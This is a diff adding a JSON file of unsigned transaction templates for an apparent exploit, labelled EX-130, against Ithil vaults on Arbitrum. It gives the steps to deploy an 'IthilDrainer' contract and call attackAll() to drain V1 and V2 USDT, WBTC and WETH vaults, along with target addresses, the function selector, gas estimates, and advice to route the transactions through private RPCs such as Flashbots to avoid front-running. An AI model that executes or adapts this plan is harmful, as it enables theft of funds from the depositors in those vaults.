@@ -1,0 +1,37 @@
+{
+ "chain_id": 42161,
+ "pinned_block": 536397272,
+ "note": "Unsigned transaction templates for EX-130 at block 536397272. Preferred path is the Foundry script BroadcastIthil.s.sol (deploys IthilDrainer then calls attackAll with 0.034 ETH). Populate nonce/gas/fees from your own RPC; never embed keys. Primary private RPC: Flashbots Protect Arbitrum REDACTED/arbitrum or MEV Blocker/bloXroute if available; fallback Arbitrum sequencer feed via normal RPC (atomic single-tx attack).",
+ "transactions": [
+  {
+   "step": 1,
+   "action": "deploy",
+   "contract": "IthilDrainer",
+   "to": null,
+   "value_wei": "0",
+   "data_note": "creation bytecode compiled from broadcast/IthilDrainer.sol (forge build)",
+   "gas_estimate": 4288240
+  },
+  {
+   "step": 2,
+   "action": "call",
+   "to": "<deployed IthilDrainer address>",
+   "function": "attackAll()",
+   "selector": "0xafe9e566",
+   "value_wei": "34000000000000000",
+   "gas_estimate": 7368060,
+   "note": "Single atomic call: wraps 0.034 ETH, buys exact 20 USDT and 40,000 sat WBTC, drains V1 USDT / V2 USDT / V2 WBTC / V2 WETH vaults with buffer=10, swaps proceeds to WETH, unwraps and returns ETH to sender."
+  }
+ ],
+ "key_addresses": {
+  "V1_SERVICE": "0xb18865C919ADd78862D412AD253536d4C1C178Db",
+  "V2_SERVICE": "0x85fAAf0Dfc4E2Fb09B242249bcb3E7944f007211",
+  "V1_USDT_VAULT": "0x8b002cf7380403329627149aA3D730E633BF1D33",
+  "V2_USDT_VAULT": "0xc8d237311E9D7178b9DcadCE2F154053536B25C1",
+  "V2_WETH_VAULT": "0x695f4c97D3fa483654340eFFE257bfe9855efE34",
+  "V2_WBTC_VAULT": "0x597f2B7604e2B1CF001f2BCD882F75d53B1ea586",
+  "SWAP_ROUTER": "0xE592427A0AEce92De3Edee1F18E0157C05861564",
+  "UNI_V3_WETH_USDT_500": "0x641C00A822e8b671738d32a431a4Fb6074E5c79d",
+  "UNI_V3_WETH_WBTC_500": "0x2f5e87C9312fa29aed5c179E456625D79015299c"
+ }
+}
